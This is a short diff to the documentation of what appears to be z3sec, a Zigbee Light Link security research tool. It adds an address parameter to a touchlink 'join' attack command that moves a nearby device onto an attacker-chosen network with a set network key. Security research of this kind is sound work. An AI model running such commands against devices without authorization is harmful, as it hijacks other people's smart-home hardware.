@@ -90,6 +90,6 @@ _Please note that this attack requires knowledge of the ZLL Master Key. Please p
 
 To join a touchlink-enabled device to another network, please run following command:
 
-`z3sec_touchlink --sdr -c 20 join --channel_new 26 --pan_id_new 0xABCD --network_key A0A1A2A3A4A5A6A7A8A9AAABACADAEAF`
+`z3sec_touchlink --sdr -c 20 join --channel_new 26 --pan_id_new 0xABCD --addr_new 0x1234 --network_key A0A1A2A3A4A5A6A7A8A9AAABACADAEAF`
 
-This command scans for devices on channel 20, and if a target was found, joins the device to the network with PAN ID `0xABCD` on channel 26 and sets the network key to `0xA0A1A2A3A4A5A6A7A8A9AAABACADAEAF`.
+This command scans for devices on channel 20, and if a target was found, joins the device (now referred to as address ´0x1234´) to the network with PAN ID `0xABCD` on channel 26 and sets the network key to `0xA0A1A2A3A4A5A6A7A8A9AAABACADAEAF`.
